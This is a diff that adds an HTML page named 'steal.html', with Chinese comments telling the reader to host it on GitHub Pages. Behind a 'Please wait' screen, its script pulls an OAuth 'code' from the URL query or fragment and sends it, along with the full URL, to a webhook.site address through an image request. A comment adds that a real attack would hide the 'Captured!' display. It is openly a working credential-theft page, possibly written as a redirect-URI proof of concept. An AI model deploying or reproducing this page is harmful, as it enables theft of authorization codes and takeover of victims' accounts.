@@ -1,0 +1,45 @@
+<!-- steal.html -->
+<!-- 部署到 GitHub Pages: https://你的用户名.github.io/steal.html -->
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body>
+    <p>Please wait...</p>
+    <script>
+        // 获取完整 URL（包括 # 后面的 fragment）
+        var fullUrl = window.location.href;
+
+        // 从 URL 参数中提取 code
+        var urlParams = new URLSearchParams(window.location.search);
+        var code = urlParams.get('code');
+
+
+        // 从 hash fragment 中也尝试提取（以防 code 在 # 后面）
+        var hash = window.location.hash;
+        if (!code && hash) {
+        var hashParams = new URLSearchParams(hash.substring(1));
+        code = hashParams.get('code');
+        }
+
+
+        // 把完整 URL 和 code 发送到 webhook.site 记录
+        var webhook = "https://webhook.site/e01e6b9c-53d8-475e-8c9b-456ea6816c54";
+
+
+        var img = new Image();
+        img.src = webhook
+        + "?stolen_code=" + encodeURIComponent(code || "none")
+        + "&full_url=" + encodeURIComponent(fullUrl)
+        + "&fragment=" + encodeURIComponent(hash || "none")
+        + "&timestamp=" + Date.now();
+
+        // 页面显示结果（仅测试用，实际攻击会隐藏）
+        document.body.innerHTML = "<h2>Captured!</h2>"
+        + "<p>Code: " + (code || "not in query string") + "</p>"
+        + "<p>Full URL: " + fullUrl + "</p>"
+        + "<p>Fragment: " + (hash || "none") + "</p>";
+    </script>
+</body>
+</html>
